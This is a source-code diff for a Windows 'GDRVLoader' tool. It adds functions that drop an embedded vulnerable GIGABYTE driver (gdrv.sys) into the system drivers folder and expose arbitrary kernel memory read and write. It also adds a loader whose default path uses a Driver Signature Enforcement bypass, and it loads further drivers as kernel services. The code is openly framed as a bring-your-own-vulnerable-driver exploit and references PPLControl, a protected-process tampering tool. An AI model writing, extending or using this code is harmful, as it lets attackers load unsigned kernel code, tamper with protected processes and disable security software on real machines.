@@ -26,12 +26,79 @@
  */
 #include "gdrvloader/global.h"
 #include "gdrvloader/binary/dropper.h"
+#include <winreg.h>
 
 /* 漏洞驱动释放路径（与 GDRVLoader 原版一致） */
 static const wchar_t* k_LoaderDriverPath = L"C:\\Windows\\System32\\Drivers\\gdrv.sys";
 
 /* 保存最后一次 NTSTATUS，供调用方查询 */
 static NTSTATUS g_LastNtStatus = STATUS_SUCCESS;
+
+
+/* ------------------------------------------------------------------
+ * Service-based driver loading (used by testsigning variants).
+ * The service name matches the driver filename stem so GdrvUnloadDriver
+ * (NtUnloadDriver on the same registry path) can unload it unchanged.
+ * ------------------------------------------------------------------ */
+static void DriverPathToServiceName(const wchar_t* path, wchar_t* name, size_t nameChars)
+{
+    if (!name || nameChars == 0) return;
+    name[0] = L'\0';
+    if (!path) return;
+    const wchar_t* base = path;
+    for (const wchar_t* p = path; *p; ++p)
+        if (*p == L'\\' || *p == L'/') base = p + 1;
+    size_t i = 0;
+    while (base[i] && base[i] != L'.' && i + 1 < nameChars) {
+        name[i] = base[i];
+        ++i;
+    }
+    name[i] = L'\0';
+}
+
+static int ServiceLoadDriver(const wchar_t* driverPath)
+{
+    wchar_t svcName[MAX_PATH];
+    DriverPathToServiceName(driverPath, svcName, MAX_PATH);
+    if (svcName[0] == L'\0') {
+        g_LastNtStatus = STATUS_INVALID_PARAMETER;
+        return 1;
+    }
+
+    SC_HANDLE scm = OpenSCManagerW(NULL, NULL, SC_MANAGER_ALL_ACCESS);
+    if (!scm) {
+        g_LastNtStatus = STATUS_ACCESS_DENIED;
+        printf("[ServiceLoader] OpenSCManager failed: %lu\n", GetLastError());
+        return 2;
+    }
+    SC_HANDLE svc = CreateServiceW(
+        scm, svcName, svcName, SERVICE_ALL_ACCESS, SERVICE_KERNEL_DRIVER,
+        SERVICE_DEMAND_START, SERVICE_ERROR_NORMAL, driverPath,
+        NULL, NULL, NULL, NULL, NULL);
+    if (!svc) {
+        DWORD err = GetLastError();
+        if (err == ERROR_SERVICE_EXISTS) {
+            svc = OpenServiceW(scm, svcName, SERVICE_ALL_ACCESS);
+        }
+        if (!svc) {
+            g_LastNtStatus = (NTSTATUS)err;
+            printf("[ServiceLoader] CreateService failed: %lu\n", err);
+            CloseServiceHandle(scm);
+            return 3;
+        }
+    }
+    BOOL ok = StartServiceW(svc, 0, NULL);
+    DWORD err = GetLastError();
+    CloseServiceHandle(svc);
+    CloseServiceHandle(scm);
+    if (!ok && err != ERROR_SERVICE_ALREADY_RUNNING) {
+        g_LastNtStatus = (NTSTATUS)err;
+        printf("[ServiceLoader] StartService failed: %lu\n", err);
+        return 4;
+    }
+    g_LastNtStatus = STATUS_SUCCESS;
+    return 0;
+}
 
 extern "C" {
 
@@ -128,6 +195,64 @@ int GdrvUnloadDriver(const wchar_t* driverPath)
 unsigned long GdrvGetLastStatus(void)
 {
     return (unsigned long)g_LastNtStatus;
+}
+
+
+/*
+ * GdrvIoStart / GdrvIoStop - persistent GIO device for embedded PPLControl.
+ * Drops the embedded signed GIO driver from bytes and keeps the device open.
+ */
+int GdrvIoStart(void)
+{
+    if (!DropDriverFromBytes(k_LoaderDriverPath)) {
+        g_LastNtStatus = STATUS_UNSUCCESSFUL;
+        return 1;
+    }
+    g_LastNtStatus = GioStartPersistent(k_LoaderDriverPath);
+    return NT_SUCCESS(g_LastNtStatus) ? 0 : 2;
+}
+
+int GdrvIoStop(void)
+{
+    g_LastNtStatus = GioStopPersistent();
+    DeleteFileW(k_LoaderDriverPath);
+    return NT_SUCCESS(g_LastNtStatus) ? 0 : 1;
+}
+
+int GdrvReadKernel(unsigned long long Address, void* Buffer, unsigned long Size)
+{
+    g_LastNtStatus = GioReadKernel((ULONG_PTR)Address, Buffer, Size);
+    return NT_SUCCESS(g_LastNtStatus) ? 0 : 1;
+}
+
+int GdrvWriteKernel(unsigned long long Address, const void* Buffer, unsigned long Size)
+{
+    g_LastNtStatus = GioWriteKernel((ULONG_PTR)Address, Buffer, Size);
+    return NT_SUCCESS(g_LastNtStatus) ? 0 : 1;
+}
+
+/*
+ * Variant-aware driver load/unload. GSH_VARIANT_BYOVD uses the GDRV DSE
+ * bypass; testsigning variants load drivers through the Service Control
+ * Manager (requires test signing enabled and, for -testsigning-cer, the
+ * HFunction2013 certificate installed).
+ */
+int GshLoadDriver(const wchar_t* targetDriverPath)
+{
+#ifdef GSH_VARIANT_TESTSIGNING
+    printf("[ServiceLoader] Loading test-signed driver via SCM: %ls\n", targetDriverPath);
+    return ServiceLoadDriver(targetDriverPath);
+#elif defined(GSH_VARIANT_TESTSIGNING_CER)
+    printf("[ServiceLoader] Loading certificate-signed driver via SCM: %ls\n", targetDriverPath);
+    return ServiceLoadDriver(targetDriverPath);
+#else
+    return GdrvLoadDriver(targetDriverPath);
+#endif
+}
+
+int GshUnloadDriver(const wchar_t* driverPath)
+{
+    return GdrvUnloadDriver(driverPath);
 }
 
 } /* extern "C" */
